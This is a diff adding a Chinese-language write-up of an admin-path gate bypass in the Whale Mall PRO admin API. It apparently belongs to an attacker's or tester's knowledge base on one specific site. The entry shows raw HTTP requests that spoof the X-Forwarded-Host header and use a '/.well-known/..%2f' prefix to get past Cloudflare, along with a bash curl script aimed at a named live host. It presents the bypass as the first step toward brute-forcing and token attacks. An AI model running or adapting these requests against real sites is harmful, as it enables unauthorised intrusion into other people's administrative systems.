@@ -1,0 +1,91 @@
+# 鲸商城PRO adminApi 后台路径门 + X-Forwarded-Host 绕过
+
+入口点：`https://<TARGET>/index.php/adminApi/<任意动作>`
+（CF 后用 `/.well-known/..%2f` 前缀旁路：`https://<TARGET>/.well-known/..%2findex.php/adminApi/<动作>`）
+
+## 原始请求 / 响应
+
+### A. 基线：无 XFH → 命中后台路径门（85B）
+
+```
+POST /.well-known/..%2findex.php/adminApi/manage.User/list HTTP/1.1
+Host: <TARGET>
+Content-Type: application/json
+
+{}
+```
+
+```
+HTTP/1.1 200
+{"code":500,"msg":"请使用正确的后台路径访问","time":1794313531,"data":[]}
+```
+体积 85B。
+
+### B. 加任意非空 X-Forwarded-Host → 进入鉴权中间件（58B）
+
+```
+POST /.well-known/..%2findex.php/adminApi/manage.User/list HTTP/1.1
+Host: <TARGET>
+Content-Type: application/json
+X-Forwarded-Host: foo
+
+{}
+```
+
+```
+HTTP/1.1 200
+{"code":500,"msg":"系统未授权或已过期","data":[]}
+```
+体积 58B。
+
+实测 foo / localhost / 127.0.0.1 / www.<主域> / admin.<主域> 均得 58B（矩阵 139 条全 58B）。
+
+### C. 阴性对照（证明不是万能放行）
+
+```
+X-Real-Host: admin.<主域>          → 仍 85B「请使用正确的后台路径访问」
+X-Forwarded-Host;（空值）          → 仍 85B
+```
+
+即：只认 `X-Forwarded-Host` 这一个头，且值非空即可，值内容不校验。
+
+### D. 对照：白名单动作本来就免登录，说明 85B 是「按动作白名单的路径门」
+
+```
+POST /.well-known/..%2findex.php/adminApi/System/config HTTP/1.1
+Content-Type: application/json
+
+{}
+```
+
+```
+HTTP/1.1 200   (3334B)
+{"code":200,"msg":"success","data":{"website":{...},"system":{"menu":[...]},"js":[...]}}
+```
+
+## 原理推断
+
+后台入口在路由层做了一个「路径门」：判断当前请求是否来自被认可的后台地址（本意应为比对 Host / 某个白名单域），但取的是 `X-Forwarded-Host` 而不校验值，只要该头非空就视为「来自后台域」，从而把 85B 的拒绝分支跳过，交给后面的鉴权中间件处理。
+
+影响：仅破坏「隐藏后台入口」这一层纵深防御；鉴权中间件仍在，58B「系统未授权或已过期」即证明仍需有效 admin token。低危。但对攻击者是**前置开关**：所有 adminApi 的动作级探测、口令爆破、token 侧攻击都必须先过这道门。
+
+## 复现脚本（bash）
+
+```bash
+T=https://f.sdyck.com
+P='/.well-known/..%2findex.php/adminApi/manage.User/list'
+
+echo '[1] 基线（期望 85B / 请使用正确的后台路径访问）'
+curl -s --noproxy '*' -w '\n%{size_download}B\n' -X POST "$T$P" \
+  -H 'Content-Type: application/json' --data '{}' --max-time 20
+
+echo '[2] XFH=foo（期望 58B / 系统未授权或已过期）'
+curl -s --noproxy '*' -w '\n%{size_download}B\n' -X POST "$T$P" \
+  -H 'Content-Type: application/json' -H 'X-Forwarded-Host: foo' \
+  --data '{}' --max-time 20
+```
+
+## 与同站其它条目的关系
+
+- 与「登录失败锁定按 X-Forwarded-For 计数」（kb 600）同属「代理头被采信」家族，但根因与头名不同：那条是**计数键**可伪造，本条是**后台地址判定**可伪造。
+- 与「/merchantApi CAPTCHA sign 离线自算」等条目中的 `/.well-known/..%2f` 前缀是同一 CF 旁路手法，本条不依赖它也能复现（直连源站即可）。
